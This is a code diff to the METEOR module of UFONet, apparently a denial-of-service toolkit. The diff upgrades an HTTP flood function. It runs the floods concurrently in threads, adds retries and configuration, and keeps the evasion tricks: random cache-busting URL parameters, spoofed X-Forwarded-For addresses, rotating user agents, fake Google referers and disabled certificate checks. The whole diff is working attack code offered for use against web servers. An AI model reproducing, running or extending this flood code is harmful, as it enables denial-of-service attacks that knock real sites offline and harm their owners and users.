@@ -9,7 +9,8 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
-import sys, random, string, time
+import sys, random, string, threading
+from concurrent.futures import ThreadPoolExecutor
 try:
     import requests
     import urllib3
@@ -22,38 +23,49 @@ except ImportError:
     import requests
     import urllib3
     urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+from core.mods._attack_common import AttackConfig, random_public_ip
 
 # UFONet GoldenEye / HULK style (METEOR) - HTTP flood with cache-busting unique URIs
 
 def _rand(n):
     return ''.join(random.choice(string.ascii_letters + string.digits) for _ in range(n))
 
-def meteorize(self, target, rounds, proxy, timeout):
-    n=0
-    proxyD = {"http": proxy, "https": proxy}
-    try:
-        for i in range(int(rounds)):
-            n += 1
-            self.user_agent = random.choice(self.agents).strip()
-            params = {
-                _rand(6): _rand(8),
-                _rand(6): _rand(8),
-                '_': str(random.randint(1, 10**12)),
-                'rnd': _rand(12),
-            }
-            headers = {
-                'User-Agent': str(self.user_agent),
-                'Accept': '*/*',
-                'Cache-Control': 'no-cache, max-age=0',
-                'Pragma': 'no-cache',
-                'X-Forwarded-For': '.'.join(str(random.randint(1,254)) for _ in range(4)),
-                'Referer': 'https://www.google.com/?q=' + _rand(8),
-            }
+def meteorize(self, target, rounds, proxy=None, timeout=5, config=None):
+    cfg = config if config is not None else AttackConfig(proxy=proxy, timeout=timeout)
+    proxies = cfg.proxies()
+    timeout_s = cfg.connect_timeout(5)
+    attempts = cfg.retries + 1
+    def strike(index):
+        headers = cfg.headers({
+            'Accept': '*/*',
+            'Cache-Control': 'no-cache, max-age=0',
+            'Pragma': 'no-cache',
+        })
+        if 'User-Agent' not in headers:
+            headers['User-Agent'] = str(random.choice(self.agents).strip())
+        if 'X-Forwarded-For' not in headers:
+            headers['X-Forwarded-For'] = random_public_ip()
+        if 'Referer' not in headers:
+            headers['Referer'] = 'https://www.google.com/?q=' + _rand(8)
+        params = {
+            _rand(6): _rand(8),
+            _rand(6): _rand(8),
+            '_': str(random.randint(1, 10**12)),
+            'rnd': _rand(12),
+        }
+        for attempt in range(attempts):
             try:
-                requests.get(target, params=params, headers=headers, proxies=proxyD, verify=False, timeout=timeout)
-                print("[Info] [AI] [METEOR] Strike ["+str(n)+"] -> [HIT!]")
+                cfg.pace()
+                requests.get(target, params=params, headers=headers, proxies=proxies, verify=False, timeout=timeout_s)
+                print("[Info] [AI] [METEOR] Strike ["+str(index+1)+"] -> [HIT!]")
+                return
             except Exception:
-                print("[Error] [AI] [METEOR] Failed strike ["+str(n)+"]")
+                if attempt + 1 >= attempts:
+                    print("[Error] [AI] [METEOR] Failed strike ["+str(index+1)+"]")
+    workers = min(max(1, int(rounds)), cfg.worker_count())
+    try:
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            list(pool.map(strike, range(int(rounds))))
     except Exception:
         print("[Error] [AI] [METEOR] Failing to engage... -> Is still target online? -> [Checking!]")
 
@@ -71,6 +83,6 @@ class GOLDENEYE(object):
             self.agents = ['Mozilla/5.0 (UFONet-METEOR)']
         self.user_agent = self.agents[0]
 
-    def attacking(self, target, rounds, proxy=None, timeout=5):
+    def attacking(self, target, rounds, proxy=None, timeout=5, config=None):
         print("[Info] [AI] HTTP cache-bust flood (METEOR) is ready to fire: [", rounds, "strikes ]")
-        meteorize(self, target, rounds, proxy, timeout)
+        meteorize(self, target, rounds, proxy, timeout, config)
